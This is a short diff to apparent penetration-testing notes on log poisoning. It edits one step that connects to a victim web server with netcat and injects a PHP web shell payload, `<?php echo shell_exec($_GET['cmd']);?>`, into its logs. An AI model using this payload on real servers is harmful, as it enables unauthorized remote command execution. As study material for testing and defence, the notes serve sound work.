@@ -13,4 +13,4 @@ To display content
 ## Contaminating Log Files
 Make log file to contain PHP code
 * In attacker IP, `nc -nv victim_ip 80`
-* Key in the above connection: `<?php echo shell_exec($_GET['cmd']);?>`
+* Key in and press ENTER several times: `<?php echo shell_exec($_GET['cmd']);?>`
